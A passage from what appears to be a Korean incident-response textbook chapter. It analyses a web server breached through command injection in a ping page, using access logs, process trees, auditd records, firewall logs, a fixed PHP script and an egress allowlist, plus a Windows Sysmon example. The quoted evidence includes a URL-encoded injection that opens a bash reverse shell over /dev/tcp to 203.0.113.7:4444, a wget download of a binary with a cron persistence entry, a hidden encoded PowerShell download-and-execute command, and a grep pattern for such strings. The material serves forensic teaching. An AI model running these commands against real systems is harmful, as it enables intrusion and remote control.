+<path d="M330 196 L498 196" class="ln" marker-end="url(#k18m4)"/>
+<text x="110" y="222" class="t-sb">⑥ 셸이 밖으로 연결: 10.0.0.15:45122 → 203.0.113.7:4444 (SYN)</text>
+<path d="M500 230 L92 230" class="ln-bad" marker-end="url(#k18m5)"/>
+<text x="110" y="258" class="t-s">⑦ 같은 연결 위에서 명령 입력과 결과 출력이 오간다</text>
+<path d="M92 266 L498 266" class="ln-bad-dash" marker-end="url(#k18m5)"/>
+<path d="M498 276 L92 276" class="ln-bad-dash" marker-end="url(#k18m5)"/>
+<text x="506" y="300" class="t-s">⑧ wget</text>
+<path d="M500 306 L648 306" class="ln-bad" marker-end="url(#k18m5)"/>
+<path d="M648 322 L502 322" class="ln-dash" marker-end="url(#k18m6)"/>
+<text x="560" y="340" class="t-c t-s">/tmp/.x/upd</text>
+<rect x="420" y="352" width="160" height="32" rx="6" class="bx-key"/><text x="500" y="373" class="t-c t-sk">⑨ crontab: 10분마다 upd</text>
+</svg>
+<figcaption><b>그림 K18-5</b> 사고의 메시지 순서. ①~③은 명령 삽입 가능 여부를 시험한 단계, ④~⑥은 셸을 넘겨받은 단계, ⑧~⑨는 도구 반입과 지속성 설치다. 붉은 선이 공격자가 시작한 흐름이다.</figcaption>
+</figure>
+
+<h3>증거 ① 웹 접근 로그: 어디로 들어왔나</h3>
+
+<pre><code>1 203.0.113.7 - - [08/Dec/2026:03:38:55 +0900] "GET /admin/ HTTP/1.1" 404 196 "-" "curl/8.5.0"
+2 203.0.113.7 - - [08/Dec/2026:03:38:56 +0900] "GET /backup.zip HTTP/1.1" 404 196 "-" "curl/8.5.0"
+3 203.0.113.7 - - [08/Dec/2026:03:40:47 +0900] "GET /tools/ping.php?host=127.0.0.1 HTTP/1.1" 200 412 "-" "curl/8.5.0"
+4 203.0.113.7 - - [08/Dec/2026:03:41:02 +0900] "GET /tools/ping.php?host=127.0.0.1%3Bid HTTP/1.1" 200 466 "-" "curl/8.5.0"
+5 203.0.113.7 - - [08/Dec/2026:03:41:30 +0900] "GET /tools/ping.php?host=127.0.0.1%3Buname%20-a HTTP/1.1" 200 519 "-" "curl/8.5.0"
+6 203.0.113.7 - - [08/Dec/2026:03:44:09 +0900] "GET /tools/ping.php?host=127.0.0.1%3Bbash%20-c%20%22bash%20-i%20%3E%26%20%2Fdev%2Ftcp%2F203.0.113.7%2F4444%200%3E%261%22 HTTP/1.1" 200 - "-" "curl/8.5.0"</code></pre>
+
+<ul>
+<li><strong>1~2행</strong>: 있을 법한 경로를 차례로 두드려 404를 받는다. 사용자 에이전트(User-Agent)가 브라우저가 아닌 <code>curl</code>이다. 자동화된 정찰이다.</li>
+<li><strong>3행</strong>: 핑 진단 페이지의 정상 사용. 응답 412바이트가 기준값이 된다.</li>
+<li><strong>4행</strong>: <code>%3B</code>는 세미콜론(;)이다. 셸에서 세미콜론은 명령 구분자이므로 서버가 <code>ping … 127.0.0.1;id</code>를 실행했다면 <code>id</code>도 실행된다. 응답이 412에서 466바이트로 54바이트 늘었다. <code>uid=33(www-data) gid=33(www-data) groups=33(www-data)</code>와 줄바꿈의 길이(53+1)와 같다. 명령 삽입이 성공한 근거다.</li>
+<li><strong>5행</strong>: 운영체제와 커널 버전을 확인한다(<code>%20</code>은 공백). 다음 단계(권한 상승 도구 선택)를 위한 정보 수집이다.</li>
+<li><strong>6행</strong>: URL 디코딩하면 <code>127.0.0.1;bash -c "bash -i &gt;&amp; /dev/tcp/203.0.113.7/4444 0&gt;&amp;1"</code>다. <code>/dev/tcp/주소/포트</code>는 디스크의 파일이 아니라 bash가 리디렉션 대상으로 해석해 TCP(Transmission Control Protocol) 연결을 여는 특수 경로다. <code>bash -i</code>는 대화형 셸, <code>&gt;&amp;</code>는 표준 출력과 오류를, <code>0&gt;&amp;1</code>은 표준 입력을 그 연결로 돌린다. 기본 셸이 dash인 Debian에서는 <code>sh</code>가 이 문법을 모르므로 <code>bash -c</code>로 감쌌다. 크기 칸의 <code>-</code>는 Combined 형식의 <code>%b</code>가 본문 0바이트를 찍는 방식이다(기록 누락이 아니다). 이 줄은 셸 세션이 끝난 뒤에야 파일에 쓰였다(2절 심화).</li>
+</ul>
+
+<pre><code># grep -Ei '%3B|%7C|%26%26|%60|%24%28|/dev/tcp|%2Fdev%2Ftcp' /var/log/apache2/access.log* | awk '{print $1}' | sort | uniq -c
+      3 203.0.113.7
+# python3 -c 'import sys, urllib.parse; print(urllib.parse.unquote(sys.argv[1]))' '127.0.0.1%3Buname%20-a'
+127.0.0.1;uname -a</code></pre>
+
+<ul>
+<li>1행: 셸 메타문자를 URL 인코딩(URL Encoding)한 값과 <code>/dev/tcp</code>를 찾는다. <code>%3B</code>는 세미콜론, <code>%7C</code>는 파이프, <code>%26%26</code>은 &amp;&amp;, <code>%60</code>은 백틱, <code>%24%28</code>은 달러 기호와 여는 괄호(명령 치환)다. 이것들을 대소문자 무시(-i)로 찾아 출발지 IP별로 센다. 순환된 옛 로그까지 보려고 <code>access.log*</code>를 쓴다(압축된 .gz는 <code>zgrep</code>).</li>
+<li>2행: 사람이 읽을 수 있게 디코딩한다. 디코딩은 분석 환경에서 하고, 디코딩한 명령을 그대로 실행하지 않는다.</li>
+</ul>
+
+<h3>증거 ② 프로세스 트리와 연결: 지금 무엇이 도는가</h3>
+
+<pre><code># ps -eo user,pid,ppid,etime,args --forest
+USER         PID    PPID     ELAPSED COMMAND
+root         640       1  1-02:12:05 /usr/sbin/cron -f
+root        5230     640       15:14  \_ /usr/sbin/CRON -f
+www-data    5231    5230       15:14      \_ /bin/sh -c /tmp/.x/upd &gt;/dev/null 2&gt;&amp;1
+www-data    5232    5231       15:14          \_ /tmp/.x/upd
+root         911       1  1-02:11:40 /usr/sbin/apache2 -k start
+www-data    1822     911    21:40:02  \_ /usr/sbin/apache2 -k start
+www-data    5101    1822       21:05  |   \_ sh -c ping -c 1 127.0.0.1;bash -c "bash -i &gt;&amp; /dev/tcp/203.0.113.7/4444 0&gt;&amp;1"
+www-data    5104    5101       21:05  |       \_ bash -i
+www-data    1823     911    21:40:02  \_ /usr/sbin/apache2 -k start
+# ss -tnp | grep -E 'pid=(5104|5232),'
+ESTAB 0      0      10.0.0.15:45122   203.0.113.7:4444  users:(("bash",pid=5104,fd=2),("bash",pid=5104,fd=1),("bash",pid=5104,fd=0))
+ESTAB 0      0      10.0.0.15:51880  198.51.100.9:443   users:(("upd",pid=5232,fd=3))</code></pre>
+
+<figure class="fig">
+<svg viewBox="0 0 720 300" role="img" xmlns="http://www.w3.org/2000/svg"><title>정상 웹 서버와 침해된 웹 서버의 프로세스 트리 비교</title><defs><marker id="k18m7" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker><marker id="k18m8" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah-bad" d="M0 0L10 5L0 10z"/></marker></defs>
+<text x="170" y="20" class="t-c t-b">평소: 핑 페이지 정상 사용</text>
+<text x="530" y="20" class="t-c t-b">침해 뒤</text>
+<rect x="70" y="36" width="200" height="34" rx="6" class="bx-plain"/><text x="170" y="58" class="t-c">apache2 (www-data)</text>
+<rect x="70" y="100" width="200" height="34" rx="6" class="bx-plain"/><text x="170" y="122" class="t-c">sh -c "ping -c 1 …"</text>
+<rect x="70" y="164" width="200" height="34" rx="6" class="bx-plain"/><text x="170" y="186" class="t-c">ping (1초 안에 종료)</text>
+<path d="M170 70 L170 100" class="ln" marker-end="url(#k18m7)"/><path d="M170 134 L170 164" class="ln" marker-end="url(#k18m7)"/>
+<text x="170" y="226" class="t-c t-s">짧게 살았다 사라진다. 외부 연결 없음</text>
+<rect x="430" y="36" width="200" height="34" rx="6" class="bx-plain"/><text x="530" y="58" class="t-c">apache2 (www-data)</text>
+<rect x="430" y="100" width="200" height="34" rx="6" class="bx-cipher"/><text x="530" y="122" class="t-c">sh -c "ping …;bash -c …"</text>
+<rect x="430" y="164" width="200" height="34" rx="6" class="bx-cipher"/><text x="530" y="186" class="t-c t-b">bash -i (21분째)</text>
+<path d="M530 70 L530 100" class="ln" marker-end="url(#k18m7)"/><path d="M530 134 L530 164" class="ln-bad" marker-end="url(#k18m8)"/>
+<rect x="430" y="232" width="200" height="56" rx="6" class="bx-note"/><text x="530" y="254" class="t-c t-sk">fd 0·1·2 → 같은 소켓</text><text x="530" y="276" class="t-c t-sk">→ 203.0.113.7:4444</text>
+<path d="M530 198 L530 232" class="ln-bad" marker-end="url(#k18m8)"/>
+<text x="360" y="118" class="t-c t-sb">명령 문자열</text><text x="360" y="182" class="t-c t-sb">오래 사는 셸</text><text x="360" y="262" class="t-c t-sb">입출력 = 소켓</text>
+</svg>
+<figcaption><b>그림 K18-6</b> 같은 웹 애플리케이션의 평소 모습과 침해 뒤의 프로세스 트리. 이 앱은 원래 sh를 띄우므로 "웹 서버 밑에 sh가 있다"만으로는 판단할 수 없다. 판단 근거는 명령 문자열, 수명, 입출력의 연결 대상 세 가지다.</figcaption>
+</figure>
+
+<ul>
+<li><strong>ps 1~4행</strong>: cron이 www-data의 작업을 실행해 <code>/tmp/.x/upd</code>가 15분째 돌고 있다. Debian의 cron은 작업마다 <code>CRON -f</code> 자식을 만들고 그 밑에서 <code>sh -c</code>로 명령을 실행한다. 임시 디렉터리 안의 숨김 디렉터리(.x)에서 실행 파일이 도는 것 자체가 비정상이다.</li>
+<li><strong>ps 5~9행</strong>: Apache 작업 프로세스(1822) 밑의 <code>sh -c</code>가 디코딩한 6행 명령 그대로이고, 그 밑의 <code>bash -i</code>가 21분 5초째 살아 있다. 셸 구현과 명령 형태에 따라 중간에 <code>bash -c</code> 프로세스가 하나 더 보이기도 한다.</li>
+<li><strong>ss 1행</strong>: bash(5104)의 fd 0·1·2가 모두 203.0.113.7:4444 연결이다. 셸의 입출력이 원격지에 붙어 있다. 로컬 포트 45122는 운영체제가 고른 임시 포트(Ephemeral Port)이고, 원격 포트 4444가 공격자가 고른 고정값이다.</li>
+<li><strong>ss 2행</strong>: upd가 198.51.100.9:443에 붙어 있다. 내려받기 서버가 곧 C&amp;C 서버로도 쓰인다. 443번이라 겉보기에는 HTTP를 TLS(Transport Layer Security)로 감싼 HTTPS(HTTP over TLS) 통신과 구별되지 않는다.</li>
+</ul>
+
+<h3>증거 ③ 감사 로그: 누가 무엇을 실행했나</h3>
+
+<p>auditd는 리눅스 커널의 감사(Audit) 기능이 넘겨주는 시스템 호출(System Call) 기록을 파일에 남기는 데몬이다. 이 서버는 웹 서버 계정(UID 33)이 실행하는 모든 프로그램을 기록하도록 규칙을 넣어 두었다.</p>
+
+<pre><code># auditctl -a always,exit -F arch=b64 -S execve -F euid=33 -k web_exec
+# ausearch -k web_exec
+----
+time-&gt;Tue Dec  8 03:41:02 2026
+type=PROCTITLE msg=audit(1796668862.517:4021): proctitle=7368002D630070696E67202D632031203132372E302E302E313B6964
+type=CWD msg=audit(1796668862.517:4021): cwd="/var/www/html/tools"
+type=EXECVE msg=audit(1796668862.517:4021): argc=3 a0="sh" a1="-c" a2=70696E67202D632031203132372E302E302E313B6964
+type=SYSCALL msg=audit(1796668862.517:4021): arch=c000003e syscall=59 success=yes exit=0 a0=55d0c3e1a2b0 a1=55d0c3e1a2e8 a2=55d0c3e1a300 a3=0 items=2 ppid=1822 pid=5090 auid=4294967295 uid=33 gid=33 euid=33 suid=33 fsuid=33 egid=33 sgid=33 fsgid=33 tty=(none) ses=4294967295 comm="sh" exe="/usr/bin/dash" key="web_exec"
+# ausearch -k web_exec -i | grep EXECVE
+type=EXECVE msg=audit(…03:41:02.517:4021) : argc=3 a0=sh a1=-c a2=ping -c 1 127.0.0.1;id
+type=EXECVE msg=audit(…03:44:09.220:4033) : argc=3 a0=sh a1=-c a2=ping -c 1 127.0.0.1;bash -c "bash -i &gt;&amp; /dev/tcp/203.0.113.7/4444 0&gt;&amp;1"
+type=EXECVE msg=audit(…03:47:31.004:4071) : argc=5 a0=wget a1=-q a2=-O a3=/tmp/.x/upd a4=http://198.51.100.9/upd
+type=EXECVE msg=audit(…03:49:12.611:4090) : argc=2 a0=crontab a1=/tmp/.x/c</code></pre>
+
+<ul>
+<li><strong>1행(규칙)</strong>: <code>-a always,exit</code> 시스템 호출이 끝날 때 항상 기록, <code>-F arch=b64</code> 64비트 호출 번호표 사용, <code>-S execve</code> 프로그램 실행 호출, <code>-F euid=33</code> 유효 사용자가 www-data일 때만, <code>-k web_exec</code> 검색용 이름표. 이 명령은 재부팅하면 사라지므로 <code>/etc/audit/rules.d/</code>의 규칙 파일에 같은 줄을 넣어 고정한다.</li>
+<li><strong>PROCTITLE·EXECVE</strong>: 인자에 공백·따옴표·제어 문자가 들어 있으면 auditd는 문자열 대신 16진수로 기록한다. 위 a2는 <code>ping -c 1 127.0.0.1;id</code>의 16진수다. <code>ausearch -i</code>가 풀어서 보여 준다. 웹 로그 4행과 같은 초(03:41:02)다.</li>
+<li><strong>SYSCALL</strong>: <code>arch=c000003e</code>는 x86-64, 그 아키텍처에서 <code>syscall=59</code>가 execve다. <code>ppid=1822</code>는 ps에서 본 Apache 작업 프로세스다. <code>auid=4294967295</code>는 32비트 −1, 곧 "로그인 사용자 미지정"이다. 사람이 SSH(Secure Shell)로 로그인해 실행했다면 그 사람의 UID가 auid로 따라다닌다. 데몬이 띄운 프로세스라는 근거다.</li>
+<li><strong>-i 출력</strong>: 명령 삽입 시험 → 셸 연결 → 도구 반입 → 지속성 등록이 순서대로 보인다. 그림 K18-4의 감사 로그 사건이 여기서 나왔다. 날짜 부분의 표기는 로캘에 따라 다르므로 줄였다.</li>
+</ul>
+
+<div class="deep"><strong>심화 — auid는 왜 바뀌지 않나</strong>
+<p>auid(Audit UID, 로그인 UID)는 로그인할 때 PAM(Pluggable Authentication Modules)의 감사 모듈이 프로세스에 한 번 기록하는 값으로, 그 뒤 <code>su</code>나 <code>sudo</code>로 uid·euid가 바뀌어도 자식 프로세스에 그대로 물려진다. 그래서 "root로 무엇이 실행됐나"뿐 아니라 "처음 로그인한 사람이 누구였나"를 따라갈 수 있다. 부팅 때 시작된 데몬은 로그인을 거치지 않았으므로 auid가 설정되지 않은 값(4294967295, <code>ausearch -i</code>에서는 unset)이다. 웹 서버 밑에서 auid가 unset인 셸은 "누군가 로그인해서 쓴 셸"이 아니라 "서비스가 띄운 셸"이라는 뜻이다. 반대로 auid가 실제 사용자 UID인데 그 사용자가 그 시각에 로그인한 기록이 없다면 계정 도용을 의심한다.</p>
+</div>
+
+<h3>증거 ④ 아웃바운드 로그와 허용 목록: 왜 나갈 수 있었나</h3>
+
+<pre><code># iptables -S OUTPUT
+-P OUTPUT ACCEPT
+-A OUTPUT -m owner --uid-owner 33 -m conntrack --ctstate NEW -j LOG --log-prefix "WEB-OUT " --log-uid
+# grep 'WEB-OUT' /var/log/kern.log
+Dec  8 03:44:10 web01 kernel: [81234.567890] WEB-OUT IN= OUT=eth0 SRC=10.0.0.15 DST=203.0.113.7 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=40211 DF PROTO=TCP SPT=45122 DPT=4444 WINDOW=64240 RES=0x00 SYN URGP=0 UID=33 GID=33
+Dec  8 03:47:31 web01 kernel: [81435.102114] WEB-OUT IN= OUT=eth0 SRC=10.0.0.15 DST=198.51.100.9 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=7716 DF PROTO=TCP SPT=40318 DPT=80 WINDOW=64240 RES=0x00 SYN URGP=0 UID=33 GID=33</code></pre>
+
+<ul>
+<li><strong>규칙</strong>: 기본 정책이 ACCEPT라 웹 서버 계정의 새 연결을 기록만 하고 막지는 않는다(<code>-m owner --uid-owner 33</code>은 로컬 프로세스가 만든 패킷을 소유 UID로 고르는 조건으로 OUTPUT·POSTROUTING 체인에서만 쓸 수 있다. <code>--log-uid</code>는 로그 줄에 UID를 붙인다).</li>
+<li><strong>로그 1행</strong>: <code>IN=</code>이 비고 <code>OUT=eth0</code>이다. 이 서버 자신이 만들어 내보낸 패킷이다. SYN(Synchronize) 플래그가 있으니 새 연결 시작이고, UID=33이므로 웹 서버 계정이 연 연결이다. 웹 서버는 요청에 응답하는 쪽이지 외부 4444번에 먼저 연결할 이유가 없다.</li>
+<li><strong>로그 2행</strong>: 3분 뒤 같은 계정이 198.51.100.9의 80번으로 연결했다. 감사 로그의 wget과 같은 초다.</li>
+</ul>
+
+<figure class="fig">
+<svg viewBox="0 0 720 270" role="img" xmlns="http://www.w3.org/2000/svg"><title>아웃바운드 허용 목록 적용 전후</title><defs><marker id="k18m9" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker><marker id="k18m10" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah-bad" d="M0 0L10 5L0 10z"/></marker></defs>
+<text x="175" y="20" class="t-c t-b">전: OUTPUT 기본 허용</text>
+<text x="545" y="20" class="t-c t-b">후: 웹 계정은 허용 목록만</text>
+<rect x="20" y="40" width="110" height="200" rx="8" class="bx-plain"/><text x="75" y="130" class="t-c t-b">web01</text><text x="75" y="152" class="t-c t-s">www-data</text>
+<rect x="210" y="40" width="130" height="40" rx="6" class="bx-proc"/><text x="275" y="65" class="t-c t-sk">DB 10.0.0.20:3306</text>
+<rect x="210" y="100" width="130" height="40" rx="6" class="bx-proc"/><text x="275" y="125" class="t-c t-sk">DNS 10.0.0.2:53</text>
+<rect x="210" y="160" width="130" height="40" rx="6" class="bx-cipher"/><text x="275" y="185" class="t-c t-sk">203.0.113.7:4444</text>
+<rect x="210" y="210" width="130" height="34" rx="6" class="bx-cipher"/><text x="275" y="232" class="t-c t-sk">198.51.100.9:80</text>
+<path d="M130 60 L208 60" class="ln" marker-end="url(#k18m9)"/>
+<path d="M130 120 L208 120" class="ln" marker-end="url(#k18m9)"/>
+<path d="M130 180 L208 180" class="ln-bad" marker-end="url(#k18m10)"/>
+<path d="M130 226 L208 226" class="ln-bad" marker-end="url(#k18m10)"/>
+<path d="M360 30 L360 255" class="ln-thin"/>
+<rect x="390" y="40" width="110" height="200" rx="8" class="bx-plain"/><text x="445" y="130" class="t-c t-b">web01</text><text x="445" y="152" class="t-c t-s">www-data</text>
+<rect x="580" y="40" width="130" height="40" rx="6" class="bx-proc"/><text x="645" y="65" class="t-c t-sk">DB 10.0.0.20:3306</text>
+<rect x="580" y="100" width="130" height="40" rx="6" class="bx-proc"/><text x="645" y="125" class="t-c t-sk">DNS 10.0.0.2:53</text>
+<rect x="580" y="160" width="130" height="84" rx="6" class="bx"/><text x="645" y="196" class="t-c t-sk">그 밖의 모든 곳</text><text x="645" y="216" class="t-c t-sb">LOG 후 REJECT</text>
+<path d="M500 60 L578 60" class="ln" marker-end="url(#k18m9)"/>
+<path d="M500 120 L578 120" class="ln" marker-end="url(#k18m9)"/>
+<path d="M500 200 L540 200" class="ln-bad"/><text x="552" y="206" class="t-c t-bad">✕</text>
+</svg>
+<figcaption><b>그림 K18-7</b> 출구 쪽 통제의 효과. 같은 명령 삽입이 다시 성공해도 셸이 바깥으로 연결하지 못하고, 시도는 로그로 남는다. 이렇게 나가는 트래픽을 걸러 내는 것을 Egress 필터링(Egress Filtering)이라 한다.</figcaption>
+</figure>
+
+<pre><code># 웹 서버 계정의 아웃바운드를 허용 목록으로 (규칙은 위에서부터 처음 맞는 것이 적용된다)
+iptables -A OUTPUT -o lo -j ACCEPT
+iptables -A OUTPUT -m conntrack --ctstate ESTABLISHED,RELATED -j ACCEPT
+iptables -A OUTPUT -m owner --uid-owner 33 -p tcp -d 10.0.0.20 --dport 3306 -j ACCEPT
+iptables -A OUTPUT -m owner --uid-owner 33 -p udp -d 10.0.0.2 --dport 53 -j ACCEPT
+iptables -A OUTPUT -m owner --uid-owner 33 -j LOG --log-prefix "WEB-OUT-DENY " --log-uid
+iptables -A OUTPUT -m owner --uid-owner 33 -j REJECT</code></pre>
+
+<ul>
+<li>1~2행: 루프백(Loopback)과 이미 맺어진 연결(들어온 HTTP 요청에 대한 응답 포함)은 통과시킨다. 이 줄이 없으면 웹 서비스 자체가 멈춘다.</li>
+<li>3~4행: 웹 애플리케이션이 실제로 쓰는 목적지만 연다(DB, 내부 DNS[Domain Name System]). 패키지 업데이트는 root가 하므로 UID 33 규칙에 걸리지 않는다.</li>
+<li>5~6행: 나머지는 기록한 뒤 거부한다. 기록이 먼저여야 한다. REJECT 뒤에 둔 LOG는 실행되지 않는다. 규칙 작성의 상세는 <a href="k16-security-devices.html">K16</a>에서 다룬다.</li>
+</ul>
+
+<h3>대응: 원인부터 재발 방지까지</h3>
+
+<pre><code>&lt;?php
+// 고친 ping.php: 입력을 IP 형식으로만 받고, 셸 인자로 넘길 때 따옴표로 감싼다
+$host = $_GET['host'] ?? '';
+if (!filter_var($host, FILTER_VALIDATE_IP)) {
+    http_response_code(400);
+    exit('invalid host');
+}
+echo '&lt;pre&gt;' . htmlspecialchars(shell_exec('ping -c 1 ' . escapeshellarg($host))) . '&lt;/pre&gt;';</code></pre>
+
+<ul>
+<li>4행: <code>FILTER_VALIDATE_IP</code>는 IPv4·IPv6(Internet Protocol version 6) 주소 형식이 아니면 false를 돌려준다. 세미콜론 같은 문자가 섞인 값은 여기서 거부된다(허용 목록 검증).</li>
+<li>8행: <code>escapeshellarg</code>는 값 전체를 작은따옴표로 감싸 셸이 하나의 인자로만 해석하게 한다. 입력 검증과 함께 쓰는 이중 방어다. 셸을 거치지 않는 방법(언어의 네트워크 함수 사용)이 있으면 그것이 더 낫다. 출력은 <code>htmlspecialchars</code>로 감싸 화면 출력 쪽 XSS도 막는다.</li>
+</ul>
+
+<div class="tbl-wrap">
+<table>
+<thead><tr><th>단계</th><th>이 사고에서 할 일</th><th>근거·이유</th></tr></thead>
+<tbody>
+<tr><td>증거 보존</td><td>ps·ss·<code>/proc/5104</code>, <code>/proc/5232/exe</code> 사본, 메모리, 웹·감사·커널 로그 사본과 해시</td><td>프로세스를 죽이면 연결·메모리 정보가 사라진다(휘발성 순서[Order of Volatility])</td></tr>
+<tr><td>격리(Containment)</td><td>경계 방화벽에서 203.0.113.7, 198.51.100.9 차단, web01을 격리 VLAN(Virtual LAN, 논리적으로 나눈 LAN[Local Area Network])으로, ping.php 접근 차단</td><td>공격자의 조작 통로와 내려받기·C&amp;C 통로를 끊는다</td></tr>
+<tr><td>근절(Eradication)</td><td>5104·5232 종료, <code>crontab -r -u www-data</code>, <code>/tmp/.x</code> 제거, ping.php 수정, 웹 루트 전체에서 다른 웹셸(Web Shell)·변조 파일 검색</td><td>지속성 장치를 남기면 10분 뒤 되살아난다. 원인 취약점을 고치지 않으면 다시 들어온다</td></tr>
+<tr><td>복구</td><td>root 획득 흔적이 없으면 정리 후 강화 감시하에 재개, 의심스러우면 재구축. www-data가 읽을 수 있던 DB 접속 정보 등 비밀값 교체</td><td>공격자는 www-data 권한으로 설정 파일을 읽었을 수 있다</td></tr>
+<tr><td>재발 방지</td><td>아웃바운드 허용 목록, 웹 방화벽(WAF, Web Application Firewall) 규칙, auditd 규칙 유지, <code>/tmp</code> noexec 마운트, PHP <code>disable_functions</code> 검토</td><td>입력 검증이 다시 뚫려도 다음 단계를 막는 다층 방어</td></tr>
+</tbody>
+</table>
+</div>
+
+<h3>윈도우 서버에서는: 프로세스 생성 기록</h3>
+
+<p>같은 사고가 IIS(Internet Information Services) 서버에서 일어나면 리눅스의 auditd 자리를 윈도우 보안 로그의 4688(프로세스 생성)과 Sysmon(System Monitor)의 이벤트 1(프로세스 생성)·3(네트워크 연결)·22(DNS 질의)가 대신한다. Sysmon은 마이크로소프트가 배포하는 무료 시스템 서비스로, 설치하면 프로세스·네트워크·파일·레지스트리 활동을 Microsoft-Windows-Sysmon/Operational 로그에 남긴다. 4688에 명령줄까지 남기려면 "프로세스 만들기 감사"와 "프로세스 만들기 이벤트에 명령줄 포함" 정책을 켜야 한다(<a href="k01-windows-ops.html#s10">K01 10절</a>).</p>
+
+<pre><code>Process Create:                                  (Sysmon 이벤트 1, 일부 필드 생략)
+UtcTime: 2026-12-08 01:20:15.331
+ProcessId: 6120
+Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+CommandLine: powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0A…(생략)
+CurrentDirectory: c:\windows\system32\inetsrv\
+User: IIS APPPOOL\DefaultAppPool
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: cmd.exe /c powershell.exe -nop -w hidden -enc SQBFAFgA…(생략)
+
+PS&gt; [Text.Encoding]::Unicode.GetString([Convert]::FromBase64String('SQBFAFgAIAAoAE4AZQB3AC0A'))
+IEX (New-</code></pre>
+
+<ul>
+<li><strong>UtcTime</strong>: Sysmon은 UTC로 남긴다. KST로는 10:20:15다.</li>
+<li><strong>User</strong>: IIS 응용 프로그램 풀(Application Pool) 계정이다. 리눅스의 www-data에 해당한다. 웹 서비스 계정이 PowerShell을 띄운 것이다.</li>
+<li><strong>ParentImage</strong>: 부모는 cmd.exe이고, 그 cmd.exe의 이벤트 1을 찾으면 부모가 IIS 작업자 프로세스 <code>w3wp.exe</code>다. w3wp.exe → cmd.exe → powershell.exe는 웹 애플리케이션을 통한 명령 실행(웹셸 또는 명령 삽입)의 전형적 모양이다.</li>
+<li><strong>CommandLine</strong>: <code>-nop</code>(-NoProfile), <code>-w hidden</code>(-WindowStyle Hidden), <code>-enc</code>(-EncodedCommand)는 PowerShell 매개변수의 줄임형이다. -EncodedCommand의 값은 UTF-16LE 문자열을 Base64로 인코딩한 것이라 영문이면 "A"가 한 글자 걸러 끼는 모양(SQBFAFgA…)이 된다.</li>
+<li><strong>디코딩</strong>: 앞부분만 풀어도 <code>IEX (New-</code>, 곧 Invoke-Expression으로 무언가를 내려받아 메모리에서 바로 실행하는 형태임을 알 수 있다. 전체 스크립트는 PowerShell 운영 로그의 4104(스크립트 블록 로깅)에 디코딩된 채로 남는다(정책을 켠 경우).</li>
+</ul>
+
+<figure class="fig">
+<svg viewBox="0 0 720 200" role="img" xmlns="http://www.w3.org/2000/svg"><title>IIS 서버에서 웹을 통한 명령 실행의 프로세스 사슬과 남는 이벤트</title><defs><marker id="k18m11" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker><marker id="k18m12" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah-bad" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="10" y="30" width="140" height="50" rx="6" class="bx-plain"/><text x="80" y="52" class="t-c t-b">w3wp.exe</text><text x="80" y="70" class="t-c t-s">IIS 작업자</text>
+<rect x="190" y="30" width="140" height="50" rx="6" class="bx-cipher"/><text x="260" y="52" class="t-c t-b">cmd.exe /c</text><text x="260" y="70" class="t-c t-s">웹이 띄운 셸</text>
+<rect x="370" y="30" width="160" height="50" rx="6" class="bx-cipher"/><text x="450" y="52" class="t-c t-b">powershell.exe</text><text x="450" y="70" class="t-c t-s">-nop -w hidden -enc</text>
+<rect x="570" y="30" width="140" height="50" rx="6" class="bx-cipher"/><text x="640" y="52" class="t-c t-b">외부 연결</text><text x="640" y="70" class="t-c t-s">198.51.100.23:80</text>
+<path d="M150 55 L188 55" class="ln-bad" marker-end="url(#k18m12)"/><path d="M330 55 L368 55" class="ln-bad" marker-end="url(#k18m12)"/><path d="M530 55 L568 55" class="ln-bad" marker-end="url(#k18m12)"/>
+<rect x="10" y="110" width="700" height="72" rx="6" class="bx-note"/>
+<text x="80" y="134" class="t-c t-sk">IIS 웹 로그</text><text x="80" y="156" class="t-c t-sk">요청 URL</text>
+<text x="260" y="134" class="t-c t-sk">4688 · Sysmon 1</text><text x="260" y="156" class="t-c t-sk">부모 = w3wp.exe</text>
+<text x="450" y="134" class="t-c t-sk">4688 · Sysmon 1</text><text x="450" y="156" class="t-c t-sk">4104 디코딩 스크립트</text>
+<text x="640" y="134" class="t-c t-sk">Sysmon 3 · 22</text><text x="640" y="156" class="t-c t-sk">방화벽·프록시</text>
+<path d="M80 80 L80 110" class="ln-dash"/><path d="M260 80 L260 110" class="ln-dash"/><path d="M450 80 L450 110" class="ln-dash"/><path d="M640 80 L640 110" class="ln-dash"/>
+</svg>
+<figcaption><b>그림 K18-8</b> IIS 서버에서 같은 유형의 사고가 남기는 사슬과 기록. 아랫줄이 각 단계의 증거다. 웹 서버 작업자 프로세스가 셸·스크립트 엔진의 부모가 되는 것 자체를 탐지 규칙으로 삼는다.</figcaption>
+</figure>
+
+<div class="tip"><strong>답안 쓰는 법 — 리버스 셸</strong>
+<ul>
+<li>단답 "이 공격의 이름": 리버스 셸(역방향 셸, Reverse Shell). 근거 키워드: <code>/dev/tcp</code>, 셸 fd 0·1·2 = 소켓, 서버가 먼저 연 아웃바운드 연결.</li>
+<li>"방화벽이 있었는데 왜 막지 못했나": "인바운드만 통제하고 아웃바운드를 기본 허용했기 때문이다. 서버가 먼저 연결을 여는 리버스 셸은 인바운드 규칙에 걸리지 않는다."</li>
+<li>대응은 세 층으로: 침투 원인(명령 삽입 수정) + 실행 이후(아웃바운드 허용 목록) + 탐지(웹 서버 계정의 execve 감사·셸의 외부 연결 경보).</li>
+</ul>
+</div>
+
+<div class="trap"><strong>자주 틀리는 점</strong>
+<ul>
+<li>"4444번 포트가 서버에 열려 있다"고 쓰면 틀린다. 4444는 공격자 쪽 대기 포트이고, 서버 쪽은 임시 포트(45122)다.</li>
